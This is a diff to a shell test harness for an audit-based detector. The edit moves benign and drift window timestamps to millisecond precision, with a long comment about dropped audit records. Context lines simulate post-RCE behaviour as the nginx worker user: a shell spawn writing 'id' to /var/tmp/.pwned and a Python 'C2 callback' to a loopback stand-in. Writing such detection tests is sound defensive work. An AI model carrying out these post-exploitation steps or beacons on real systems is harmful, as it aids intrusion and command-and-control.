@@ -52,14 +52,30 @@ req / >/dev/null
 req /upstream >/dev/null
 
 echo "[harness] benign window"
-B0=$(date +%s.%N)
+# Window bounds are captured at MILLISECOND granularity (audit timestamps are
+# ms-truncated: msg=audit(1796454151.624:...)). A nanosecond-precision bound
+# (date +%s.%N) sits ABOVE the ms-truncated timestamp of any audit event in
+# the SAME millisecond as the bound, so the first records of a window — e.g.
+# the b1 shell-spawn exec record, the pid-chain hop check_attribution.py
+# walks through — can be silently dropped from the capture (observed live:
+# PR #32 run 47491957859, drift.audit serials 333-346 keyed id records
+# failed the chain walk because the parent shell's exec record was absent
+# from the window while the child's records were present — consistent with
+# the ms-boundary cut; the parent exec is the first audit event after D0). %3N
+# aligns the bound with the audit stamp: same-ms events compare >= t0 and
+# are kept. The bound-widening admitted at each window START is at most one
+# millisecond of the preceding declared phase (warm-up before B0, benign
+# tail before D0): declared behavior only, gate-silent (the drift-opens
+# rule's negative-lookahead excludes declared paths), and chain-complete
+# (nginx worker pids are procmap roots).
+B0=$(date +%s.%3N)
 BENIGN_RESP="$(req /; req /upstream)" || BENIGN_RESP="___http-request-failed"
-B1=$(date +%s.%N)
+B1=$(date +%s.%3N)
 printf '%s\n' "$BENIGN_RESP" | head -4
 
 echo "[harness] drift window (post-RCE chain, executed as worker uid $WORKER_UID)"
 echo "[harness] sctp module entries visible from the container: $(grep -c '^sctp ' /proc/modules 2>/dev/null || echo '?')"
-D0=$(date +%s.%N)
+D0=$(date +%s.%3N)
 # b1: worker shell spawn — what the RCE'd worker does first
 setpriv --reuid $WORKER_UID --regid $WORKER_UID --clear-groups \
   /bin/sh -c 'id > /var/tmp/.pwned' 2>/dev/null || echo "[harness] b1 spawn rc=$?"
@@ -77,7 +93,7 @@ setpriv --reuid $WORKER_UID --regid $WORKER_UID --clear-groups \
 # b5: C2 callback to the loopback stand-in (never the real C2)
 setpriv --reuid $WORKER_UID --regid $WORKER_UID --clear-groups \
   python3 -c 'import socket; s=socket.create_connection(("127.0.0.1",4446),3); s.sendall(b"GET / HTTP/1.0\r\nHost: c2-standin\r\n\r\n"); print("[harness] b5 c2 connected"); s.close()' 2>&1 || echo "[harness] b5 c2 rc=$?"
-D1=$(date +%s.%N)
+D1=$(date +%s.%3N)
 
 sleep 10   # let auditd flush the window tail before reading the log back
 
